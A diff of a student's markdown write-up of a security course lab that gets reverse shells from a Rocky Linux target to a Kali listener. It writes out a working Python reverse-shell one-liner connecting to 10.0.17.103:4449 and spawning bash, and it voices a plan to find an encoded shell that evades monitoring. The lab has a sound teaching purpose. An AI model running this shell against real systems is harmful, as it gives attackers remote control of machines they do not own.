@@ -27,7 +27,10 @@ Then, with a ```nc``` listener (same command as above) on my Kali VM, I could ru
 ![D3](https://user-images.githubusercontent.com/71083461/199618533-4570894c-d206-4ef7-acee-268aee7092cc.PNG)  
 
 Finally, back on sec335-rocky, I ran the following Python command (with a ```nc``` listener on Kali) to get a Python reverse shell (modified version of [this script](https://github.com/ylevalle/python36shells/blob/master/reverse_shell.py) found on Github by user "ylevalle"):
-* ```python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.103',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"```
+* ```python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.103',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"```  
+
+Screenshot of above Python reverse shell process:  
+![D4](https://user-images.githubusercontent.com/71083461/199620056-58390901-c3b8-4b59-81c4-c2742bec8df0.PNG)  
 
 
 ## Stripped commands
@@ -53,7 +56,7 @@ python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.S
 # Reflection
 * Make sure to know what interface (eth0, wg0) I should be targeting for that lab.
 * Reverse shells are a powerful tool in a attackers toolbox. Once a initial foothold is gained, implementing one of the above reverse shells is game over for the defense.
-* From our Wireshark captures in 8.1 and 8.2, monitoring traffic to see if there is any suspicious activity happening is vital, in that same vain, I also want to explore and find a more encoded reverse shell (the same way that Weevely is a encoded webshell.)
+* From our Wireshark captures in 8.1 and 8.2, monitoring traffic to see if there is any suspicious activity happening is vital. So with that in mind, I also want to explore and find a more encoded reverse shell (the same way that Weevely is a encoded webshell.)
 # Sources
 * https://www.windowscentral.com/how-manage-microsoft-defender-antivirus-powershell-windows-10
 * https://github.com/ylevalle/python36shells/blob/master/reverse_shell.py
